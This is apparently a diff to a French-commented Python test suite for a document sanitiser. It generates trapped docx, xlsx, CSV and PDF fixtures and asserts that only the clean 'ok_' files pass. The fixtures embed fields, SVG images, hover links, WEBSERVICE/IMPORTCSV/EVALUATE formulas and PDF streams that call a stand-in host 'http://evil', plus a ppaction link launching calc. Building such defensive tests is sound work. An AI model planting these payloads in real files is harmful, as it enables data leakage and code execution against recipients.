@@ -106,7 +106,7 @@ def binaire():
 t('binaire depose', binaire)
 print('uid', os.getuid(), os.getgroups(), [l.split()[1] for l in open('/proc/self/status') if l.startswith(('CapEff', 'CapPrm', 'CapBnd', 'NoNewPrivs', 'Seccomp:'))])
 print('env', sorted(os.environ))
-w = [p for d in ('/', '/dev', '/run', '/var', '/var/tmp', '/tmp', '/usr', '/opt', '/etc', '/home', '/mnt', '/proc', '/sys') for p in [d, *glob.glob(d.rstrip('/') + '/*')] if os.access(p, os.W_OK) and not p.startswith('/proc/')]
+w = [p for d in ('/', '/dev', '/run', '/var', '/var/tmp', '/tmp', '/usr', '/opt', '/etc', '/home', '/mnt', '/proc', '/sys') for p in [d, *glob.glob(d.rstrip('/') + '/*')] if os.access(p, os.W_OK) and not p.startswith('/proc/') and not (p == '/dev/core' and os.stat(p).st_rdev == os.stat('/dev/null').st_rdev)]
 print('inscriptible', sorted(set(w)))
 """)
     out = r["stdout"]
@@ -259,6 +259,19 @@ patch('ok_lien.docx', 'leurre_champ.docx', 'word/document.xml', b'<w:body>', b'<
 # Espace de noms « Strict », et lien cliquable réutilisé comme image.
 patch('ok_lien.docx', 'strict.docx', 'word/document.xml', b'<w:body>', b'<w:body><w:p><b:blip xmlns:b="urn:b" xmlns:q="http://purl.oclc.org/ooxml/officeDocument/relationships" q:link="rId1"/></w:p>')
 rel('embed.docx', RT.HYPERLINK, 'a:blip', 'r:embed')
+# Champ inconnu ou imbriqué, survol, partage réseau, SVG, fonctions d'import.
+field('champ_inconnu.docx', ' EMBED x '); field('champ_nu.docx', '"RD" "http://evil"')
+field('ok_table.docx', ' TOC \\\\o "1-3" ')
+rel('survol.docx', RT.HYPERLINK, 'a:hlinkHover', 'r:id')
+patch('ok_hyper.docx', 'partage.docx', R, b'http://evil/', b'file://evil/')
+patch('ok_lien.docx', 'svg.docx', 'word/document.xml', b'<w:body>', b'<w:body><s:svg xmlns:s="http://www.w3.org/2000/svg"><s:feImage href="http://evil"/></s:svg>')
+patch('ok_lien.docx', 'programme.docx', 'word/document.xml', b'<w:body>', b'<w:body><b:x xmlns:b="urn:b" action="ppaction://program?file=calc"/>')
+formula('import.xlsx', '=_xlfn.IMPORTCSV("http://evil")'); formula('eval.xlsx', '=EVALUATE("WEBSER"&"VICE(1)")')
+def cle(k, v): return lambda w: w._root_object.update({NameObject('/Z'): DictionaryObject({NameObject(k): v})})
+pdf('media.pdf', cle('/Subtype', NameObject('/RichMedia'))); pdf('xfa.pdf', cle('/XFA', ArrayObject()))
+def flux(w):
+    s = DecodedStreamObject(); s.set_data(b''); s[NameObject('/F')] = TextStringObject('http://evil'); w._root_object[NameObject('/Z')] = w._add_object(s)
+pdf('flux.pdf', flux)
 # Formules dans un CSV, y compris en français et avec un séparateur choisi.
 for name, text in {
     'f1.csv': 'a,b\n1,=WEBSERVICE("http://evil")\n', 'f2.csv': 'a;b\n1;=SERVICEWEB("http://evil")\n',
@@ -269,7 +282,9 @@ for name, text in {
 """)
     assert r["outcome"] == "ok", r["stderr"]
     first = names(r)
-    assert all(n.startswith("ok_") for n in first) and len(first) == 6, (first, r["refused"])
+    assert all(n.startswith("ok_") for n in first) and len(first) == 7, (first, r["refused"])
+    # Aucun fichier piégé ne doit être écarté pour une autre raison.
+    assert not [f for f in r["refused"] if "plus de" in f["reason"] or "illisible" in f["reason"]], r["refused"]
     print(f"    ({len(r['refused'])} refus)", end="")
 
 
